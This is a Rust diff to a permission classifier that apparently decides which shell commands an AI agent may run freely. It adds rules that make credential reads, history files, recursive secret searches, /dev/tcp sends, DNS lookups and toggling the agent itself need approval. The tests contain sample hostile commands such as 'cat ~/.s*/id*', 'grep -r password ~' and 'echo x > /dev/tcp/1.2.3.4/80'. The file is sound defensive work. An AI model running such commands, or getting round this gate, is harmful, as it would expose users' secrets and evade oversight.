@@ -116,6 +116,11 @@ const EACH: &[(&[&str], &str)] = &[
             "deploy",
             "upload",
             "tailscale",
+            "dig",
+            "nslookup",
+            "drill",
+            "host",
+            "ping",
             "taildrop",
             "kdeconnect-cli",
             "localsend",
@@ -176,6 +181,8 @@ const EACH: &[(&[&str], &str)] = &[
             "strace",
             "gdb",
             "systemd-run",
+            "alias",
+            "trap",
             "at",
             "batch",
             "qs",
@@ -238,10 +245,32 @@ const EACH: &[(&[&str], &str)] = &[
         ],
         POWER,
     ),
-    (&["crontab", "enable", "mask", "disable", "autostart", "hook", "chsh", "passwd", "usermod", "visudo"], STARTUP),
+    (
+        &[
+            "crontab",
+            "enable",
+            "mask",
+            "disable",
+            "autostart",
+            "hook",
+            "chsh",
+            "passwd",
+            "usermod",
+            "visudo",
+            "plugin",
+            "plugin-add",
+            "plugin-enable",
+            "anarchy-plugin-add",
+            "anarchy-plugin-enable",
+            "anarchy-shell",
+        ],
+        STARTUP,
+    ),
     (
         &[
             "secret-tool",
+            "printenv",
+            "show-environment",
             "pass",
             "gpg",
             "gpg2",
@@ -313,7 +342,6 @@ const LOOKS: &[&str] = &[
     "sha512sum",
     "b2sum",
     "which",
-    "ps",
     "pgrep",
     "pidof",
     "lsblk",
@@ -333,7 +361,6 @@ const LOOKS: &[&str] = &[
     "ffprobe",
     "pdfinfo",
     "locale",
-    "getent",
     "blkid",
     "sensors",
     "comm",
@@ -621,7 +648,7 @@ fn anarchy_name(words: &[String]) -> Option<String> {
 fn looks_only(words: &[String]) -> bool {
     let name = words[0].as_str();
     let args = &words[1..];
-    if args.iter().any(|a| private_path(Path::new(a))) {
+    if args.iter().any(|a| private_path(Path::new(a)) || private_pattern(a)) || searches_everything(words) {
         return false;
     }
     let has = |list: &[&str]| {
@@ -629,6 +656,9 @@ fn looks_only(words: &[String]) -> bool {
     };
     let short = |c: char| args.iter().any(|a| a.starts_with('-') && !a.starts_with("--") && a.contains(c));
     match name {
+        // Without a dash, `ps e` shows what every program was started with.
+        "ps" => args.iter().all(|a| a.starts_with('-') || matches!(a.as_str(), "aux" | "ax" | "auxf" | "axf")),
+        "getent" => args.first().is_some_and(|a| a == "passwd" || a == "group"),
         "date" => !has(&["--set"]) && !short('s'),
         "sort" => !has(&["--output", "--compress-program"]) && !short('o') && !short('T'),
         "tail" => !has(&["--follow"]) && !short('f') && !short('F'),
@@ -727,10 +757,14 @@ pub fn command(text: &str) -> Level {
     if !read.unclear && read.commands.iter().all(|c| looks_only(c)) {
         return Level::Free;
     }
+    if plain.contains("/dev/tcp/") || plain.contains("/dev/udp/") {
+        return Level::Each(SENDS);
+    }
     if let Some(why) = find(EACH) {
         return Level::Each(why);
     }
-    if read.commands.iter().flatten().any(|w| private_path(Path::new(w))) || private_text(&plain) {
+    let private = |w: &String| private_path(Path::new(w)) || private_pattern(w);
+    if read.commands.iter().any(|c| searches_everything(c) || c.iter().any(private)) || private_text(&plain) {
         return Level::Each(PRIVATE);
     }
     if startup_text(&plain) {
@@ -749,9 +783,63 @@ pub fn command(text: &str) -> Level {
     Level::Major
 }
 
+/// Whether a name with `*`, `?` or `[` in it could stand for a private one.
+/// Only in hidden folders, which such a pattern has to name to reach.
+fn private_pattern(word: &str) -> bool {
+    fn fits(pattern: &[u8], name: &[u8]) -> bool {
+        match pattern.first() {
+            None => name.is_empty(),
+            Some(b'[') => true,
+            Some(b'*') => (0..=name.len()).any(|n| fits(&pattern[1..], &name[n..])),
+            Some(b'?') => !name.is_empty() && fits(&pattern[1..], &name[1..]),
+            Some(c) => name.first() == Some(c) && fits(&pattern[1..], &name[1..]),
+        }
+    }
+    word.split('/').any(|part| part.starts_with('.') && part != "." && part != "..")
+        && word
+            .split('/')
+            .filter(|part| part.contains(['*', '?', '[']))
+            .any(|part| PRIVATE_NAMES.iter().chain(&["jill", "gh"]).any(|n| fits(part.as_bytes(), n.as_bytes())))
+}
+
+/// Whether a search goes through whole folders that hold private places.
+fn searches_everything(words: &[String]) -> bool {
+    let flag = |c: &[char]| words.iter().any(|w| w.starts_with('-') && !w.starts_with("--") && w.contains(c));
+    let long = |names: &[&str]| words.iter().any(|w| names.iter().any(|n| w.starts_with(n)));
+    let deep = match words[0].rsplit('/').next().unwrap_or_default() {
+        "grep" | "egrep" | "fgrep" | "zgrep" => {
+            flag(&['r', 'R', 'd']) || long(&["--recursive", "--dereference-recursive", "--directories"])
+        }
+        "rg" => flag(&['u', '.']) || long(&["--hidden", "--unrestricted", "--no-ignore"]),
+        "ag" | "ack" | "ugrep" => true,
+        _ => false,
+    };
+    // Fine in a named folder of the user's, or the system's own.
+    let narrow = |w: &&String| {
+        let inside = |rest: Option<&str>| {
+            rest.is_some_and(|r| !r.trim_matches('/').is_empty() && !r.trim_start_matches('/').starts_with('.'))
+        };
+        let home = w.strip_prefix("/var").unwrap_or(w).strip_prefix("/home/").and_then(|r| r.split_once('/'));
+        inside(w.strip_prefix("~/"))
+            || inside(home.map(|h| h.1))
+            || inside(w.strip_prefix("/usr/"))
+            || inside(w.strip_prefix("/etc/"))
+            || !w.starts_with(['/', '~', '.', '*', '?', '['])
+    };
+    // The first word without a dash is what to look for, unless it is a place.
+    let places: Vec<_> = words[1..]
+        .iter()
+        .filter(|w| !w.starts_with('-'))
+        .enumerate()
+        .filter(|(i, w)| *i > 0 || w.starts_with(['/', '~', '.']))
+        .map(|(_, w)| w)
+        .collect();
+    deep && (places.is_empty() || !places.iter().all(narrow))
+}
+
 /// Her own folder, socket and settings, which no action may touch.
 fn own(text: &str) -> bool {
-    ["anarchy/jill", "anarchy-jill", "anarchy.jill"].iter().any(|n| text.contains(n))
+    ["anarchy/jill", "anarchy-jill", "anarchy.jill", "toggle-jill", "toggle jill"].iter().any(|n| text.contains(n))
 }
 
 const PRIVATE_NAMES: &[&str] = &[
@@ -769,6 +857,14 @@ const PRIVATE_NAMES: &[&str] = &[
     ".kube",
     ".docker",
     ".git-credentials",
+    ".npmrc",
+    ".pypirc",
+    "hosts.yml",
+    "rclone.conf",
+    "fish_history",
+    ".bash_history",
+    ".zsh_history",
+    ".python_history",
     ".credentials.json",
     "credentials",
     "credentials.json",
@@ -823,6 +919,10 @@ const STARTUP_PLACES: &[&str] = &[
     ".config/hypr",
     ".config/anarchy/hooks",
     ".config/anarchy/plugins",
+    ".local/share/mise",
+    ".git/",
+    ".lua",
+    ".config/quickshell",
     ".local/bin",
     "share/applications",
     ".config/mise",
@@ -917,6 +1017,52 @@ mod tests {
             Level::Each(_) => "each",
             Level::Admin => "admin",
             Level::Never(_) => "never",
+        }
+    }
+
+    #[test]
+    fn roundabout_ways_to_private_things_ask_every_time() {
+        for text in [
+            "cat ~/.s*/id*",
+            "cat ~/.[s]sh/x",
+            "cat ~/.config/g?/hosts.yml",
+            "ls ~/.local/share/anarchy/j*",
+            "cp x ~/.local/share/anarchy/ji?l/memory.db",
+            "grep -r password ~",
+            "grep -rn password",
+            "grep -r token ~/.config",
+            "grep --recursive token /home/a",
+            "grep -r --regexp=token ~ ~/Documents",
+            "grep -r token *",
+            "rg --hidden token ~/Documents ~",
+            "cat ~/.bash_history",
+            "echo x > /dev/tcp/1.2.3.4/80",
+            "dig secret.example.com",
+            "anarchy plugin add x",
+            "anarchy-shell shell setPluginEnabled x true",
+            "printenv",
+        ] {
+            assert!(matches!(command(text), Level::Each(_)), "{text}: {:?}", command(text));
+        }
+        assert_ne!(command("ps auxe"), Level::Free);
+        assert_ne!(command("getent hosts secret.example.com"), Level::Free);
+        for text in [
+            "grep -rn TODO ~/Projects/x",
+            "grep -r x /usr/share/doc",
+            "ls ~/Downloads/*.iso",
+            "cat ~/.config/hypr/*.lua",
+            "ps aux",
+            "getent passwd",
+        ] {
+            assert_eq!(command(text), Level::Free, "{text}");
+        }
+        for path in [
+            "/home/a/.config/anarchy/themes/x/hyprland.lua",
+            "/home/a/.local/state/anarchy/current/theme/hyprland.lua",
+            "/home/a/.local/share/mise/shims/claude",
+            "/home/a/x/.git/hooks/pre-commit",
+        ] {
+            assert!(matches!(change(Path::new(path)), Level::Each(_)), "{path}");
         }
     }
 
@@ -1023,6 +1169,7 @@ mod tests {
             "su\\do ls",
             "jill answer yes",
             "anarchy jill ask x",
+            "anarchy toggle jill off",
             "anarchy-shell anarchy.jill allow",
             "cat ~/.local/share/anarchy/jill/memory.db",
             "wtype hello",
